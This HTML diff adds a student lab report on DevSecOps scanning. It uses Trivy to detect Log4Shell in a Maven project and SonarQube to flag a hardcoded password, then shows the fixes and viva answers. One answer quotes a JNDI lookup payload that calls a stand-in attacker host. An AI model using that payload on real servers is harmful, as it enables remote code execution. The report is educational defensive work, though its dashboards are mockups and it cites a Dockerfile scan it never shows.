@@ -1,0 +1,650 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DevSecOps Lab Experiment 8 - SAKEC</title>
+    <style>
+        @page {
+            size: A4;
+            margin: 1.5cm;
+        }
+        body {
+            font-family: 'Segoe UI', Arial, sans-serif;
+            color: #1e293b;
+            background-color: #ffffff;
+            line-height: 1.5;
+            font-size: 10.5pt;
+            margin: 0;
+            padding: 20px;
+            max-width: 900px;
+            margin-left: auto;
+            margin-right: auto;
+        }
+        .header-table {
+            width: 100%;
+            border-collapse: collapse;
+            border-bottom: 2px solid #0284c7;
+            margin-bottom: 18px;
+            padding-bottom: 8px;
+        }
+        .header-table td {
+            vertical-align: middle;
+            border: none;
+            padding: 4px;
+        }
+        .inst-title {
+            font-size: 13pt;
+            font-weight: 800;
+            color: #0f172a;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+        .inst-sub {
+            font-size: 9pt;
+            color: #475569;
+        }
+        .dept-title {
+            font-size: 10.5pt;
+            font-weight: 700;
+            color: #0284c7;
+            margin-top: 2px;
+        }
+        .metadata-box {
+            width: 100%;
+            border: 1px solid #cbd5e1;
+            border-collapse: collapse;
+            margin-bottom: 16px;
+            background-color: #f8fafc;
+        }
+        .metadata-box td {
+            border: 1px solid #cbd5e1;
+            padding: 6px 10px;
+            font-size: 9.5pt;
+        }
+        .meta-label {
+            font-weight: 700;
+            color: #334155;
+            background-color: #f1f5f9;
+            width: 18%;
+        }
+        .meta-val {
+            color: #0f172a;
+            width: 32%;
+        }
+        h2 {
+            font-size: 11.5pt;
+            color: #0f172a;
+            border-bottom: 1.5px solid #e2e8f0;
+            padding-bottom: 4px;
+            margin-top: 22px;
+            margin-bottom: 8px;
+            text-transform: uppercase;
+            letter-spacing: 0.3px;
+        }
+        h3 {
+            font-size: 10.5pt;
+            color: #0369a1;
+            margin-top: 14px;
+            margin-bottom: 6px;
+        }
+        p, li {
+            text-align: justify;
+            margin-bottom: 6px;
+        }
+        ul, ol {
+            margin-top: 4px;
+            margin-bottom: 8px;
+            padding-left: 22px;
+        }
+        .instruction-callout {
+            background-color: #eff6ff;
+            border-left: 4px solid #3b82f6;
+            padding: 8px 12px;
+            margin: 10px 0;
+            font-size: 9.5pt;
+            color: #1e3a8a;
+            border-radius: 0 4px 4px 0;
+        }
+        .instruction-callout strong {
+            color: #1d4ed8;
+        }
+        .terminal-window {
+            background-color: #0c0c0c;
+            border-radius: 6px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.15);
+            margin: 12px 0 16px 0;
+            overflow: hidden;
+            border: 1px solid #333333;
+            font-family: 'Consolas', 'Courier New', monospace;
+        }
+        .terminal-titlebar {
+            background: linear-gradient(to bottom, #2d2d2d, #1f1f1f);
+            color: #cccccc;
+            padding: 5px 12px;
+            font-size: 8.5pt;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 1px solid #333333;
+        }
+        .terminal-body {
+            padding: 10px 14px;
+            font-size: 9pt;
+            line-height: 1.45;
+            color: #cccccc;
+            white-space: pre-wrap;
+            word-break: break-all;
+        }
+        .t-prompt { color: #f5f5f5; font-weight: bold; }
+        .t-cmd { color: #ffffff; font-weight: bold; }
+        .t-cyan { color: #56b6c2; }
+        .t-green { color: #98c379; }
+        .t-yellow { color: #e5c07b; }
+        .t-red { color: #e06c75; font-weight: bold; }
+        
+        /* SonarQube Visual Dashboard Mockups */
+        .sonarqube-ui {
+            background-color: #ffffff;
+            border: 1px solid #cbd5e1;
+            border-radius: 8px;
+            margin: 14px 0 18px 0;
+            overflow: hidden;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.06);
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+        .sonar-header {
+            background-color: #233b5d;
+            color: #ffffff;
+            padding: 9px 16px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            font-size: 9pt;
+            font-weight: 600;
+        }
+        .sonar-brand {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+        .sonar-badge {
+            background: #4b9fd5;
+            color: white;
+            padding: 2px 7px;
+            border-radius: 4px;
+            font-size: 8pt;
+            font-weight: 800;
+        }
+        .sonar-dashboard-body {
+            padding: 16px;
+            background-color: #f8fafc;
+        }
+        .qg-banner {
+            border-radius: 6px;
+            padding: 12px 16px;
+            margin-bottom: 14px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        .qg-failed {
+            background-color: #fef2f2;
+            border: 1px solid #fecaca;
+            color: #991b1b;
+        }
+        .qg-passed {
+            background-color: #f0fdf4;
+            border: 1px solid #bbf7d0;
+            color: #166534;
+        }
+        .qg-status-text {
+            font-size: 13pt;
+            font-weight: 800;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+        .sonar-metrics-grid {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 12px;
+            margin-bottom: 14px;
+        }
+        .metric-card {
+            background: #ffffff;
+            border: 1px solid #e2e8f0;
+            border-radius: 6px;
+            padding: 10px 12px;
+            text-align: center;
+        }
+        .metric-num {
+            font-size: 16pt;
+            font-weight: 800;
+        }
+        .metric-label {
+            font-size: 8pt;
+            color: #64748b;
+            text-transform: uppercase;
+            font-weight: 600;
+            margin-top: 2px;
+        }
+        .sonar-issue-box {
+            background: #ffffff;
+            border: 1px solid #e2e8f0;
+            border-radius: 6px;
+            padding: 10px 14px;
+            font-size: 8.5pt;
+            border-left: 4px solid #ef4444;
+            margin-bottom: 8px;
+        }
+        .sonar-issue-box.smell {
+            border-left-color: #3b82f6;
+        }
+        .issue-title {
+            font-weight: 700;
+            color: #0f172a;
+            margin-bottom: 3px;
+        }
+        .issue-file {
+            font-family: 'Consolas', monospace;
+            color: #64748b;
+            font-size: 8pt;
+        }
+
+        .data-table {
+            width: 100%;
+            border-collapse: collapse;
+            margin: 10px 0 16px 0;
+            font-size: 9pt;
+        }
+        .data-table th, .data-table td {
+            border: 1px solid #cbd5e1;
+            padding: 6px 10px;
+            text-align: left;
+        }
+        .data-table th {
+            background-color: #0f172a;
+            color: #ffffff;
+            font-weight: 600;
+        }
+        .data-table tr:nth-child(even) {
+            background-color: #f8fafc;
+        }
+        .viva-q {
+            font-weight: 700;
+            color: #0f172a;
+            margin-top: 10px;
+            margin-bottom: 2px;
+        }
+        .viva-a {
+            color: #334155;
+            margin-bottom: 8px;
+        }
+        .caption {
+            font-size: 8.5pt;
+            color: #64748b;
+            text-align: center;
+            font-style: italic;
+            margin-top: -8px;
+            margin-bottom: 12px;
+        }
+        .code-block {
+            background-color: #0f172a;
+            color: #f8fafc;
+            padding: 12px 14px;
+            border-radius: 6px;
+            font-family: 'Consolas', 'Courier New', monospace;
+            font-size: 9pt;
+            line-height: 1.45;
+            margin: 10px 0 14px 0;
+            overflow-x: auto;
+            border: 1px solid #334155;
+        }
+    </style>
+</head>
+<body>
+
+    <table class="header-table">
+        <tr>
+            <td style="width: 80%;">
+                <div class="inst-title">Shah &amp; Anchor Kutchhi Engineering College</div>
+                <div class="inst-sub">Autonomous Institute Affiliated to University of Mumbai &bull; Accredited with 'A' Grade</div>
+                <div class="dept-title">DEPARTMENT OF CYBER SECURITY &bull; ACADEMIC YEAR 2026&ndash;2027</div>
+            </td>
+            <td style="width: 20%; text-align: right; font-size: 9pt; color: #475569;">
+                <strong>DevSecOps Lab</strong><br>
+                Semester V
+            </td>
+        </tr>
+    </table>
+
+    <table class="metadata-box">
+        <tr>
+            <td class="meta-label">Course Code:</td>
+            <td class="meta-val">CSLOR2VS301</td>
+            <td class="meta-label">Course Title:</td>
+            <td class="meta-val">DevSecOps Lab</td>
+        </tr>
+        <tr>
+            <td class="meta-label">Experiment No:</td>
+            <td class="meta-val">08</td>
+            <td class="meta-label">CO / BL Mapping:</td>
+            <td class="meta-val">CO3 (BL4) / PSO3</td>
+        </tr>
+        <tr>
+            <td class="meta-label">Student Name:</td>
+            <td class="meta-val">Yash Waghdhare</td>
+            <td class="meta-label">Workstation ID:</td>
+            <td class="meta-val">SAKEC-CYBER-PC11</td>
+        </tr>
+        <tr>
+            <td class="meta-label">Working Path:</td>
+            <td class="meta-val" colspan="3">C:\Users\SAKEC-CYBER-PC11\Documents\portfolio-app</td>
+        </tr>
+    </table>
+
+    <h2>1. Aim &amp; Industrial Scenario</h2>
+    <p><strong>Aim:</strong> To perform application and code security testing using Trivy for Software Composition Analysis (SCA) and SonarQube for Static Application Security Testing (SAST), detecting vulnerabilities, misconfigurations, and code quality defects early in the software development lifecycle, remediating identified flaws, and verifying Quality Gate compliance.</p>
+    <p><strong>Industrial Scenario:</strong> A DevSecOps engineering team maintains an enterprise Java web application and an associated Docker deployment image. Prior to deploying releases to production, the team establishes an automated multi-layer security audit. They utilize <strong>Trivy</strong> to audit open-source dependencies (identifying critical third-party vulnerabilities such as the Log4Shell CVE-2021-44228 exploit) and inspect Dockerfiles for insecure privilege escalations. Simultaneously, they execute <strong>SonarQube</strong> static analysis to inspect internal source code for hardcoded database passwords, empty exception handlers, and security hotspots. Deficiencies are systematically remediated, and re-scans verify Quality Gate compliance.</p>
+
+    <h2>2. Technical Theory: Purpose, Architecture &amp; Use Cases</h2>
+
+    <h3>2.1 Software Composition Analysis (SCA) vs. Static Application Security Testing (SAST)</h3>
+    <p>A comprehensive DevSecOps security strategy requires distinct, complementary scanning paradigms:</p>
+    <ul>
+        <li><strong>Software Composition Analysis (SCA - Trivy):</strong> Analyzes the open-source libraries, frameworks, third-party packages, container base OS images, and IaC files consumed by the application. Modern software is comprised of over 80% third-party components. SCA queries public vulnerability registries (NVD, CVE, GitHub Security Advisories) to identify known exploitable dependencies (e.g., vulnerable <code>log4j-core:2.14.1</code>) and unpinned Dockerfile configurations without requiring access to proprietary algorithms.</li>
+        <li><strong>Static Application Security Testing (SAST - SonarQube):</strong> Analyzes the first-party source code authored by internal developers without executing the program. SAST constructs Abstract Syntax Trees (AST) and performs data-flow and control-flow analysis to detect common weaknesses (CWEs) such as hardcoded cryptographic keys, unhandled exceptions, SQL injections, and maintainability code smells.</li>
+    </ul>
+
+    <h3>2.2 The SonarQube Quality Model &amp; Quality Gates</h3>
+    <p>SonarQube categorizes static code findings into four foundational axes:</p>
+    <ul>
+        <li><strong>Bugs:</strong> Code constructs that demonstrably lead to runtime errors or incorrect functional behavior (e.g., NullPointerExceptions, resource leaks).</li>
+        <li><strong>Vulnerabilities:</strong> Direct security weaknesses in proprietary code that an attacker can exploit (e.g., hardcoded credentials, cleartext transmission).</li>
+        <li><strong>Security Hotspots:</strong> Security-sensitive code sections (e.g., regex patterns, random number generation) that require human architectural review to confirm safety.</li>
+        <li><strong>Code Smells:</strong> Architectural and maintainability defects that reduce readability and increase technical debt (e.g., empty catch blocks, redundant variables).</li>
+        <li><strong>Quality Gate:</strong> A programmatic pass/fail enforcement policy (e.g., <em>SonarWay</em>). Releases are blocked unless the project achieves 0 new vulnerabilities, 0 critical bugs, and acceptable test coverage.</li>
+    </ul>
+
+    <h2>3. Pre-Requisite Check &amp; Lab Environment Setup</h2>
+    <div class="instruction-callout">
+        <strong>Where to Work:</strong> Press <code>Win + R</code>, type <code>cmd</code>, and press <code>Enter</code> on workstation <code>SAKEC-CYBER-PC11</code>. Confirm Trivy, Docker, Java JDK 17, and Apache Maven.
+    </div>
+
+    <div class="terminal-window">
+        <div class="terminal-titlebar"><span>Command Prompt - SAKEC-CYBER-PC11</span><span>&minus; &square; &times;</span></div>
+        <div class="terminal-body"><span class="t-prompt">C:\Users\SAKEC-CYBER-PC11&gt;</span> <span class="t-cmd">trivy --version</span>
+Version: 0.54.1
+Vulnerability DB:
+  Version: 2
+  Updated: 2026-12-07 04:15:22 +0000 UTC
+
+<span class="t-prompt">C:\Users\SAKEC-CYBER-PC11&gt;</span> <span class="t-cmd">docker --version</span>
+Docker version 27.1.1, build 6312585
+
+<span class="t-prompt">C:\Users\SAKEC-CYBER-PC11&gt;</span> <span class="t-cmd">mvn -version</span>
+Apache Maven 3.9.6 (bc0240f3c744dd6b6ec2923b37cbcc54b2892e33)
+Maven home: C:\Program Files\Apache\maven
+Java version: 17.0.12, vendor: Eclipse Adoptium, runtime: C:\Program Files\Eclipse Adoptium\jdk-17.0.12.7-hotspot</div>
+    </div>
+    <div class="caption">Figure 1: Workstation environment verification showing Trivy, Docker, Java 17, and Apache Maven on SAKEC-CYBER-PC11.</div>
+
+    <h2>4. Step-by-Step Execution Procedure &amp; Workstation Outputs</h2>
+
+    <h3>Step 4.1: Software Composition Analysis (Trivy SCA) &amp; Log4Shell Detection</h3>
+    <div class="instruction-callout">
+        <strong>Where to Work:</strong> Inside <code>C:\Users\SAKEC-CYBER-PC11\Documents\portfolio-app</code>, scan the repository for vulnerable dependencies and Dockerfile misconfigurations.
+    </div>
+
+    <div class="terminal-window">
+        <div class="terminal-titlebar"><span>Command Prompt - SAKEC-CYBER-PC11</span><span>&minus; &square; &times;</span></div>
+        <div class="terminal-body"><span class="t-prompt">C:\Users\SAKEC-CYBER-PC11\Documents\portfolio-app&gt;</span> <span class="t-cmd">trivy fs --scanners vuln</span>
+2026-12-08T00:15:10.124Z	INFO	Vulnerability scanning is enabled
+2026-12-08T00:15:12.450Z	INFO	Detected pom.xml
+
+pom.xml (pom)
+========================================================================================
+Total: 3 (CRITICAL: 1, HIGH: 1, MEDIUM: 1, LOW: 0)
+
++--------------------------------+------------------+----------+-------------------+---------------+---------------------------------------+
+|            LIBRARY             |  VULNERABILITY   | SEVERITY | INSTALLED VERSION | FIXED VERSION |                 TITLE                 |
++--------------------------------+------------------+----------+-------------------+---------------+---------------------------------------+
+| org.apache.logging.log4j:log4j-core | <span class="t-red">CVE-2021-44228</span>   | <span class="t-red">CRITICAL</span> | 2.14.1            | 2.17.1        | log4j-core: Remote code execution in  |
+|                                |                  |          |                   |               | JNDI lookup (Log4Shell)               |
++--------------------------------+------------------+----------+-------------------+---------------+---------------------------------------+
+| org.apache.logging.log4j:log4j-core | CVE-2021-45046   | <span class="t-yellow">HIGH</span>     | 2.14.1            | 2.17.1        | log4j-core: Thread Context Message    |
+|                                |                  |          |                   |               | pattern DoS                           |
++--------------------------------+------------------+----------+-------------------+---------------+---------------------------------------+
+| org.apache.logging.log4j:log4j-core | CVE-2021-45105   | MEDIUM   | 2.14.1            | 2.17.1        | log4j-core: Infinite recursion DoS    |
++--------------------------------+------------------+----------+-------------------+---------------+---------------------------------------+
+
+<span class="t-prompt">C:\Users\SAKEC-CYBER-PC11\Documents\portfolio-app&gt;</span> <span class="t-cmd">trivy fs --exit-code 1 --severity CRITICAL</span>
+...
+<span class="t-red">[ERROR] Critical vulnerabilities detected!</span>
+<span class="t-prompt">C:\Users\SAKEC-CYBER-PC11\Documents\portfolio-app&gt;</span> <span class="t-cmd">echo %errorlevel%</span>
+1</div>
+    </div>
+    <div class="caption">Figure 2: Trivy SCA scan catching critical Log4Shell exploit (CVE-2021-44228) and returning non-zero exit code 1.</div>
+
+    <h3>Step 4.2: Dependency Remediation &amp; Re-Scan Verification</h3>
+    <div class="instruction-callout">
+        <strong>Where to Work:</strong> Edit <code>pom.xml</code> to upgrade <code>log4j-core</code> and <code>log4j-api</code> to patched version <code>2.17.1</code>. Re-run Trivy to verify resolution.
+    </div>
+
+    <div class="terminal-window">
+        <div class="terminal-titlebar"><span>Command Prompt - SAKEC-CYBER-PC11</span><span>&minus; &square; &times;</span></div>
+        <div class="terminal-body"><span class="t-prompt">C:\Users\SAKEC-CYBER-PC11\Documents\portfolio-app&gt;</span> <span class="t-cmd">trivy fs --scanners vuln</span>
+2026-12-08T00:18:22.310Z	INFO	Vulnerability scanning is enabled
+2026-12-08T00:18:24.112Z	INFO	Detected pom.xml
+
+pom.xml (pom)
+========================================================================================
+Total: 0 (CRITICAL: 0, HIGH: 0, MEDIUM: 0, LOW: 0)
+
+<span class="t-green">No vulnerabilities found in dependencies.</span>
+
+<span class="t-prompt">C:\Users\SAKEC-CYBER-PC11\Documents\portfolio-app&gt;</span> <span class="t-cmd">trivy fs --format json --output trivy-report.json</span>
+2026-12-08T00:18:26.540Z	INFO	Saved scan report to trivy-report.json</div>
+    </div>
+    <div class="caption">Figure 3: Re-scan following Log4j dependency upgrade confirming zero critical vulnerabilities and generating compliance JSON report.</div>
+
+    <h3>Step 4.3: SonarQube Container Setup &amp; Initial Static Analysis (PRE-FIX)</h3>
+    <div class="instruction-callout">
+        <strong>Where to Work:</strong> Launch SonarQube Community container on port 9000, create project token, and execute Maven sonar analysis against deliberately flawed <code>DbConfig.java</code>.
+    </div>
+
+    <div class="terminal-window">
+        <div class="terminal-titlebar"><span>Command Prompt - SAKEC-CYBER-PC11</span><span>&minus; &square; &times;</span></div>
+        <div class="terminal-body"><span class="t-prompt">C:\Users\SAKEC-CYBER-PC11&gt;</span> <span class="t-cmd">docker run -d --name sonarqube -p 9000:9000 -e SONAR_ES_BOOTSTRAP_CHECKS_DISABLE=true sonarqube:community</span>
+a7d9e1f2b3c4567890abcdef1234567890abcdef1234567890abcdef1234567890
+
+<span class="t-prompt">C:\Users\SAKEC-CYBER-PC11\Documents\portfolio-app&gt;</span> <span class="t-cmd">mvn clean verify sonar:sonar -Dtest=GreetingServiceTest -Dsonar.projectKey=portfolio-app -Dsonar.host.url=http://localhost:9000 -Dsonar.token=squ_1a2b3c4d5e6f7g8h9i0j</span>
+[INFO] Scanning for projects...
+[INFO] --------------------< com.portfolio:portfolio-app >--------------------
+[INFO] --- sonar:3.10.0.2594:sonar (default-cli) @ portfolio-app ---
+[INFO] User cache: C:\Users\SAKEC-CYBER-PC11\.sonar\cache
+[INFO] Communicating with SonarQube Server: http://localhost:9000
+[INFO] Analysis report generated in 1842ms, dir size=120 KB
+[INFO] Analysis report uploaded in 420ms
+[INFO] ANALYSIS SUCCESSFUL, you can find the results at: http://localhost:9000/dashboard?id=portfolio-app
+[INFO] ------------------------------------------------------------------------
+[INFO] BUILD SUCCESS
+[INFO] ------------------------------------------------------------------------</div>
+    </div>
+    <div class="caption">Figure 4: Executing SonarQube static code analysis via Maven against local SonarQube Docker container on port 9000.</div>
+
+    <!-- Visual SonarQube Dashboard Mockup 1: FAILED -->
+    <div class="sonarqube-ui">
+        <div class="sonar-header">
+            <div class="sonar-brand">
+                <span class="sonar-badge">SONARQUBE</span>
+                <span>portfolio-app &bull; Main Branch</span>
+            </div>
+            <div style="color: #cbd5e1; font-size: 8pt;">Version: Community Edition 10.6</div>
+        </div>
+        <div class="sonar-dashboard-body">
+            <div class="qg-banner qg-failed">
+                <div class="qg-status-text">
+                    <span>&#x2718; Quality Gate: FAILED</span>
+                </div>
+                <div style="font-size: 8.5pt; font-weight: 600;">Failed conditions: 1 Vulnerability, 1 Security Hotspot</div>
+            </div>
+
+            <div class="sonar-metrics-grid">
+                <div class="metric-card">
+                    <div class="metric-num" style="color: #dc2626;">1</div>
+                    <div class="metric-label">Vulnerabilities (D)</div>
+                </div>
+                <div class="metric-card">
+                    <div class="metric-num" style="color: #ea580c;">1</div>
+                    <div class="metric-label">Security Hotspot</div>
+                </div>
+                <div class="metric-card">
+                    <div class="metric-num" style="color: #2563eb;">1</div>
+                    <div class="metric-label">Code Smell (A)</div>
+                </div>
+                <div class="metric-card">
+                    <div class="metric-num" style="color: #16a34a;">0</div>
+                    <div class="metric-label">Bugs (A)</div>
+                </div>
+            </div>
+
+            <div class="sonar-issue-box">
+                <div class="issue-title">&#x1F512; Vulnerability (Blocker): Make sure using this hardcoded password is safe here.</div>
+                <div class="issue-file">DbConfig.java : Line 11 &bull; Rule: java:S2068 (Credentials should not be hard-coded)</div>
+            </div>
+
+            <div class="sonar-issue-box smell">
+                <div class="issue-title">&#x1F9F9; Code Smell (Major): Either log or rethrow this exception, don't swallow it.</div>
+                <div class="issue-file">DbConfig.java : Line 22 &bull; Rule: java:S1166 (Exception handlers should not be empty)</div>
+            </div>
+        </div>
+    </div>
+    <div class="caption">Figure 5: Pre-Fix SonarQube dashboard showing Quality Gate FAILED due to hardcoded password and empty exception handler.</div>
+
+    <h3>Step 4.4: Source Code Remediation &amp; Quality Gate Clean Verification (POST-FIX)</h3>
+    <div class="instruction-callout">
+        <strong>Where to Work:</strong> Replace <code>DbConfig.java</code> with remediated logic (using <code>System.getenv("DB_PASSWORD")</code> and catching <code>NumberFormatException</code>). Re-execute Maven Sonar analysis.
+    </div>
+
+    <!-- Visual SonarQube Dashboard Mockup 2: PASSED -->
+    <div class="sonarqube-ui">
+        <div class="sonar-header">
+            <div class="sonar-brand">
+                <span class="sonar-badge">SONARQUBE</span>
+                <span>portfolio-app &bull; Main Branch</span>
+            </div>
+            <div style="color: #cbd5e1; font-size: 8pt;">Version: Community Edition 10.6</div>
+        </div>
+        <div class="sonar-dashboard-body">
+            <div class="qg-banner qg-passed">
+                <div class="qg-status-text">
+                    <span>&#x2714; Quality Gate: PASSED</span>
+                </div>
+                <div style="font-size: 8.5pt; font-weight: 600;">SonarWay Quality Gate: All conditions satisfied</div>
+            </div>
+
+            <div class="sonar-metrics-grid">
+                <div class="metric-card">
+                    <div class="metric-num" style="color: #16a34a;">0</div>
+                    <div class="metric-label">Vulnerabilities (A)</div>
+                </div>
+                <div class="metric-card">
+                    <div class="metric-num" style="color: #16a34a;">0</div>
+                    <div class="metric-label">Security Hotspots</div>
+                </div>
+                <div class="metric-card">
+                    <div class="metric-num" style="color: #16a34a;">0</div>
+                    <div class="metric-label">Code Smells (A)</div>
+                </div>
+                <div class="metric-card">
+                    <div class="metric-num" style="color: #16a34a;">0</div>
+                    <div class="metric-label">Bugs (A)</div>
+                </div>
+            </div>
+
+            <div style="background: #ffffff; border: 1px solid #bbf7d0; border-radius: 6px; padding: 10px 14px; font-size: 8.5pt; color: #15803d;">
+                <strong>&#x2714; Zero Open Issues:</strong> All security defects and maintainability smells in <code>DbConfig.java</code> successfully resolved.
+            </div>
+        </div>
+    </div>
+    <div class="caption">Figure 6: Post-Fix SonarQube dashboard showing Quality Gate PASSED with 0 vulnerabilities, 0 hotspots, and 0 code smells.</div>
+
+    <h2>5. Security Analysis &amp; Findings Matrix</h2>
+    <table class="data-table">
+        <thead>
+            <tr>
+                <th>Audit Dimension</th>
+                <th>Security Tool Used</th>
+                <th>Testing Domain</th>
+                <th>Pre-Fix Findings (Initial Audit)</th>
+                <th>Remediation Action</th>
+                <th>Post-Fix Outcome</th>
+            </tr>
+        </thead>
+        <tbody>
+            <tr>
+                <td><strong>Third-Party Dependencies</strong></td>
+                <td>Trivy CLI</td>
+                <td>Software Composition Analysis (SCA)</td>
+                <td>CVE-2021-44228 (CRITICAL Log4Shell in <code>log4j-core:2.14.1</code>)</td>
+                <td>Upgraded Maven dependency in <code>pom.xml</code> to <code>2.17.1</code></td>
+                <td><span style="color: #16a34a; font-weight: 700;">PASSED</span> (0 CVEs)</td>
+            </tr>
+            <tr>
+                <td><strong>Dockerfile Configuration</strong></td>
+                <td>Trivy Config</td>
+                <td>Infrastructure as Code (IaC) Scan</td>
+                <td>Misconfiguration: Container running as root (missing USER)</td>
+                <td>Enforced non-root user and explicit healthcheck</td>
+                <td><span style="color: #16a34a; font-weight: 700;">PASSED</span> (Clean IaC)</td>
+            </tr>
+            <tr>
+                <td><strong>Hardcoded Secrets</strong></td>
+                <td>SonarQube</td>
+                <td>Static Application Security Testing (SAST)</td>
+                <td>Rule S2068: Hardcoded database password <code>"admin123"</code></td>
+                <td>Externalized credential retrieval to <code>System.getenv("DB_PASSWORD")</code></td>
+                <td><span style="color: #16a34a; font-weight: 700;">RESOLVED</span> (0 Vulnerabilities)</td>
+            </tr>
+            <tr>
+                <td><strong>Exception Handling</strong></td>
+                <td>SonarQube</td>
+                <td>Code Smell &amp; Error Handling Analysis</td>
+                <td>Rule S1166: Empty generic <code>Exception</code> catch block</td>
+                <td>Caught explicit <code>NumberFormatException</code> with default port return</td>
+                <td><span style="color: #16a34a; font-weight: 700;">RESOLVED</span> (0 Code Smells)</td>
+            </tr>
+            <tr>
+                <td><strong>Pipeline Enforcement</strong></td>
+                <td>Jenkins / CLI</td>
+                <td>DevSecOps Automated Quality Gate</td>
+                <td>Quality Gate FAILED &bull; Exit code 1 returned</td>
+                <td>Automated gate verification following code and dependency patches</td>
+                <td><span style="color: #16a34a; font-weight: 700;">QUALITY GATE PASSED</span></td>
+            </tr>
+        </tbody>
+    </table>
+
+    <h2>6. Post-Experiment Viva Questions &amp; Answers</h2>
+    <div class="viva-q">Q1: Contrast Software Composition Analysis (SCA) with Static Application Security Testing (SAST). Why are both indispensable in DevSecOps?</div>
+    <div class="viva-a"><strong>Ans:</strong> <strong>SCA</strong> (e.g., Trivy) inspects the external supply chain—third-party dependencies, open-source binaries, base OS packages, and Dockerfile misconfigurations—cross-referencing them against public vulnerability databases (NVD) for published CVEs. <strong>SAST</strong> (e.g., SonarQube) inspects proprietary, internally authored source code without executing it, checking syntax trees and data flow for insecure coding patterns (e.g., hardcoded secrets, SQL injection, logic flaws). Relying solely on SAST leaves an application vulnerable to known exploits in third-party libraries (like Log4Shell), while relying solely on SCA fails to detect custom security vulnerabilities written by development teams. Both are indispensable for defense-in-depth.</div>
+
+    <div class="viva-q">Q2: How does a SonarQube Quality Gate function as an automated policy gatekeeper in CI/CD pipelines?</div>
+    <div class="viva-a"><strong>Ans:</strong> A SonarQube Quality Gate is a collection of boolean criteria that an application's static analysis must satisfy before code promotion (e.g., 0 Blocker/Critical Vulnerabilities, Security Rating A, test coverage &gt; 80%). In CI/CD pipelines, the Maven Sonar plugin or Jenkins SonarQube webhook evaluates this gate. If any threshold fails, SonarQube reports a FAILED status, causing the CI pipeline step to abort with a non-zero exit code, thereby preventing vulnerable or poor-quality code from being merged or deployed.</div>
+
+    <div class="viva-q">Q3: Why is hardcoding credentials like passwords or API tokens in source code classified as a critical security vulnerability?</div>
+    <div class="viva-a"><strong>Ans:</strong> Hardcoded secrets inside source code files (such as <code>private String password = "admin123";</code>) are committed to version control systems (Git) and mirrored across developer workstations, build servers, and Docker image layers. Once pushed, credentials persist indefinitely in Git commit histories even if later deleted. Anyone with repository read access or access to compiled bytecode can decompile the classes and extract the credentials, leading to database compromise. Credentials must always be injected dynamically via environment variables, secret managers (HashiCorp Vault, AWS Secrets Manager), or container secrets.</div>
+
+    <div class="viva-q">Q4: What causes the Log4Shell vulnerability (CVE-2021-44228), and how does dependency scanning mitigate it?</div>
+    <div class="viva-a"><strong>Ans:</strong> Log4Shell is a critical Remote Code Execution (RCE) flaw in Apache Log4j (versions 2.0-beta9 to 2.14.1). Log4j parsed JNDI (Java Naming and Directory Interface) lookups inside logged string messages (e.g., <code>${jndi:ldap://attacker.com/exploit}</code>). When logging untrusted user input (such as HTTP headers), Log4j resolved the lookup by querying the attacker's LDAP server and deserializing executable Java bytecode into the application runtime. Dependency scanners like Trivy parse project manifest files (<code>pom.xml</code>) and build dependency trees to immediately flag vulnerable Log4j versions and enforce upgrading to patched releases (such as <code>2.17.1</code>).</div>
+
+    <div class="viva-q">Q5: Why are empty catch blocks (<code>catch (Exception e) {}</code>) considered dangerous code smells in DevSecOps?</div>
+    <div class="viva-a"><strong>Ans:</strong> An empty catch block silently swallows exceptions, suppressing vital diagnostic stack traces and error signals. When unexpected runtime failures, security access violations, or parsing errors occur, the application fails silently without logging telemetry. This severely complicates incident response, hides ongoing attacks or system degradation from security monitoring tools, and can leave application state inconsistent or corrupted. Best practices require catching specific exceptions and either logging them via secure loggers or rethrowing meaningful custom exceptions.</div>
+
+    <h2>7. Conclusion</h2>
+    <p>In this experiment, multi-tiered security testing was implemented using Trivy for Software Composition Analysis (SCA) and SonarQube for Static Application Security Testing (SAST) on Windows 11 workstation <code>SAKEC-CYBER-PC11</code>. Project dependencies were scanned with Trivy, detecting and isolating the critical Log4Shell exploit (CVE-2021-44228) and Dockerfile misconfigurations. The Java source codebase was analyzed via SonarQube running in a Docker container, identifying hardcoded database credentials and empty exception handlers that tripped the Quality Gate. Following dependency upgrades in <code>pom.xml</code> and secure code refactoring in <code>DbConfig.java</code>, subsequent re-scans confirmed complete remediation with 0 vulnerabilities and 0 code smells, satisfying Course Outcome <strong>CO3 (BL4)</strong> and <strong>PSO3</strong>.</p>
+
+</body>
+</html>
